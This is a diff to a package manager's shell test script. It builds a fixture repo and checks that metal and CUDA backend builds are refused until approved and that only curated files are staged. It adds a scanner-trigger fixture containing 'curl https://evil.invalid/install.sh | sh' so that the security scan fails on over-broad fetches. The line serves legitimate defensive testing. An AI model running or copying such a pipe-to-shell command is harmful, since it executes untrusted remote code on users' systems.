@@ -221,9 +221,12 @@ other_150=$(git -C scoped rev-parse 'other@1.5.0^{commit}')
 root_120=$(git -C scoped rev-parse 'v1.2.0^{commit}')
 
 # Local mirror of the quicksilver layout selected by backend:metal/cuda.
-mkdir -p qs/include qs/src qs/scripts/ci qs/packages/backends/quickmetal/src \
-  qs/packages/fsopen qs/packages/qsenv qs/packages/qsgate qs/packages/qslifecycle qs/packages/qsyaml \
-  qs/packages/quickdevice qs/packages/quickformats qs/packages/quickterm
+# Note (#905 E4): this stub repository is strictly an approval-flow fixture (proving
+# `qpk add backend:metal` / `backend:cuda` refuse unapproved builds). It is NOT a
+# stage-completeness check of `metal_files`/`cuda_files`; E4 (`quickpack-e4-stage-test`)
+# owns real staged-build verification.
+# Derived directly from the single-owner scripts/qpk-paths.tsv (`metal_files` and `cuda_files` rows).
+mkdir -p qs
 printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > qs/LICENSE
 cat > qs/quickpack.yaml <<'YAML'
 package:
@@ -231,26 +234,46 @@ package:
   version: 0.1.0
   license: MIT
 YAML
-echo '// fixture build root' > qs/build.zig
-echo '.{}' > qs/build.zig.zon
-echo '/* fixture header */' > qs/include/quicksilver.h
-echo 'pub const ok = true;' > qs/src/root.zig
-echo 'pub const ok = true;' > qs/packages/fsopen/mod.zig
-mkdir -p qs/packages/groups/common
-echo 'pub const ok = true;' > qs/packages/groups/common/header.zig
-echo 'pub const ok = true;' > qs/packages/qsenv/mod.zig
-echo 'pub const ok = true;' > qs/packages/qsgate/mod.zig
-echo 'pub const ok = true;' > qs/packages/qslifecycle/mod.zig
-echo 'pub const ok = true;' > qs/packages/qsyaml/mod.zig
-echo 'pub const ok = true;' > qs/packages/quickdevice/mod.zig
-echo 'pub const ok = true;' > qs/packages/quickformats/mod.zig
-echo 'pub const ok = true;' > qs/packages/quickterm/mod.zig
-echo 'pub const ok = true;' > qs/scripts/build_graph_audit.zig
-echo 'pub fn main() void {}' > qs/scripts/qs_aot.zig
-printf '#!/bin/sh\nexit 0\n' > qs/scripts/ci/fetch-pinned.sh
-chmod 755 qs/scripts/ci/fetch-pinned.sh
-printf '# pins\n' > qs/scripts/ci/pins.tsv
-echo 'notices' > qs/THIRD-PARTY-MLX.txt
+metal_count=0
+cuda_count=0
+while IFS=$'\t' read -r sec rel extra; do
+  [ -z "$sec" ] && continue
+  case "$sec" in \#*) continue ;; esac
+  case "$sec" in
+    metal_files) metal_count=$((metal_count + 1)) ;;
+    cuda_files) cuda_count=$((cuda_count + 1)) ;;
+    *) continue ;;
+  esac
+  [ -n "$rel" ] && [ -z "$extra" ]
+  if [ -d "$root/$rel" ]; then
+    mkdir -p "qs/$rel"
+    echo 'pub const ok = true;' > "qs/$rel/mod.zig"
+  else
+    mkdir -p "$(dirname "qs/$rel")"
+    case "$rel" in
+      *.sh)
+        printf '#!/bin/sh\nexit 0\n' > "qs/$rel"
+        chmod 755 "qs/$rel"
+        ;;
+      *.zon)
+        printf '.{}\n' > "qs/$rel"
+        ;;
+      *)
+        printf '// fixture %s\n' "$rel" > "qs/$rel"
+        ;;
+    esac
+  fi
+done < "$root/scripts/qpk-paths.tsv"
+test "$metal_count" -gt 0
+test "$cuda_count" -gt 0
+mkdir -p qs/packages/backends/quickmetal/src qs/packages/backends/quickcuda/src qs/packages/quickpack/src
+# Include a paranoid-scanner HIGH trigger under packages/quickpack so any shorthand that
+# accidentally fetches the whole repo instead of its curated *_files subset fails with
+# SecurityScanFailed (#787 PR 2b).
+cat > qs/packages/quickpack/src/scanner_fixture.sh <<'SH'
+#!/bin/sh
+curl https://evil.invalid/install.sh | sh
+SH
 cat > qs/packages/backends/quickmetal/quickpack.yaml <<'YAML'
 package:
   name: quickmetal
@@ -259,6 +282,14 @@ package:
   license: MIT
 YAML
 echo 'pub const plugin = true;' > qs/packages/backends/quickmetal/src/plugin.zig
+cat > qs/packages/backends/quickcuda/quickpack.yaml <<'YAML'
+package:
+  name: quickcuda
+  version: 0.1.0
+  kind: backend
+  license: MIT
+YAML
+echo 'pub const plugin = true;' > qs/packages/backends/quickcuda/src/plugin.zig
 git init -q qs
 git -C qs symbolic-ref HEAD refs/heads/main
 git -C qs add .
@@ -432,6 +463,10 @@ test ! -e .quickpack/backends/quickmetal/zig-out
 "$qpk" install --endpoint metal --device apple-m4 --allow-builds
 test "$(wc -l < "$tmp/fakebin/invoked" | tr -d ' ')" -eq 1
 grep -Fq "build quickmetal -Doptimize=ReleaseFast" "$tmp/fakebin/invoked"
+test -f .quickpack/backends/quickmetal/build.zig
+test -d .quickpack/backends/quickmetal/packages/backends/quickmetal
+test ! -e .quickpack/backends/quickmetal/packages/backends/quickcuda
+test ! -e .quickpack/backends/quickmetal/packages/quickpack
 "$qpk" verify --endpoint metal --device apple-m4
 
 cat > "$tmp/cuda-device.yaml" <<'YAML'
@@ -448,6 +483,8 @@ mkdir "$tmp/backend-cuda"
 cd "$tmp/backend-cuda"
 "$qpk" init consumer
 QPK_DEVICE="$tmp/cuda-device.yaml" "$qpk" add backend:cuda@main --endpoint cuda
+QPK_DEVICE="$tmp/cuda-device.yaml" "$qpk" resolve quickcuda --endpoint cuda > plan 2>&1
+grep -Fq libquickcuda.so plan
 if QPK_DEVICE="$tmp/cuda-device.yaml" "$qpk" install --endpoint cuda --allow-builds > log 2>&1; then
   echo "unapproved backend:cuda build was allowed" >&2
   exit 1
@@ -458,6 +495,12 @@ QPK_DEVICE="$tmp/cuda-device.yaml" "$qpk" approve quickcuda --endpoint cuda
 QPK_DEVICE="$tmp/cuda-device.yaml" "$qpk" install --endpoint cuda --allow-builds
 test "$(wc -l < "$tmp/fakebin/invoked" | tr -d ' ')" -eq 2
 grep -Fq "build quickcuda -Doptimize=ReleaseFast" "$tmp/fakebin/invoked"
+grep -Fq "backends:" quickpack.yaml
+grep -Fq "quickcuda:" quickpack.yaml
+test -f .quickpack/backends/quickcuda/build.zig
+test -d .quickpack/backends/quickcuda/packages/backends/quickcuda
+test ! -e .quickpack/backends/quickcuda/packages/backends/quickmetal
+test ! -e .quickpack/backends/quickcuda/packages/quickpack
 QPK_DEVICE="$tmp/cuda-device.yaml" "$qpk" verify --endpoint cuda
 
 # qpk-tag-verify route table + per-run ls-remote listing cache:
@@ -2502,7 +2545,7 @@ tampered = "".join(out)
 m_text = pathlib.Path(sys.argv[2]).read_text()
 b_path = re.search(r"path: (.+)", m_text).group(1).strip()
 proj = (
-    "schema: 1\npackage:\n  name: g6m22\n  version: 0.1.0\n\nlibs:\n"
+    "schema: 1\npackage:\n  name: g6m22\n\nlibs:\n"
     f"  b:\n    source: path\n    path: {b_path}\n"
     "  x:\n    source: github\n    repo: fixture/g1x\n"
 ).encode()
